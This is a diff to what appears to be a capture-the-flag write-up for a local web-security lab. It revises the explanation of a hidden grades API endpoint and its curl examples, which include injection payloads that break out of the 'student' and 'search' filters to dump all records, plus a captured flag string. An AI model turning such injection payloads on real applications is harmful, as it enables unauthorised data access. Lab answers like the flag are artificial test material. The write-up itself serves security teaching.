@@ -133,8 +133,9 @@ Flag: FLAG{r3s3t_t0k3n_w4s_just_md5_lol}
 </p>
 
 Those paths are requested one by one. Several answer with 403, a redirect,
-or 404. `/api/grades` answers with data, including the flag, without
-authentication:
+or 404. A guest request to `/api/grades` is redirected to `/login`. After
+login, the same endpoint answers with data. Logged in as `jdoe`, the Darkly
+grade includes the flag:
 
 <p align="center">
   <img src="05-hidden-api-endpoint/Resources/api2.png" alt="App Screenshot" width="700">
@@ -452,10 +453,12 @@ same problem.
 
 ```bash
 # normal: one student's grades
-curl -s "http://localhost:4942/api/grades?student=z4p1cnx47mfy50f"
+curl -s -b "session=<any valid session>" \
+  "http://localhost:4942/api/grades?student=z4p1cnx47mfy50f"
 
 # injection: dump ALL grades regardless of student
-curl -s --get "http://localhost:4942/api/grades" --data-urlencode 'student=x" || "1"="1'
+curl -s -b "session=<any valid session>" --get \
+  "http://localhost:4942/api/grades" --data-urlencode 'student=x" || "1"="1'
 
 # forum search returns every post when the filter is broken out of
 curl -s --get "http://localhost:4942/forum" --data-urlencode 'search=zzz" || "1"="1'   # 13/13 posts
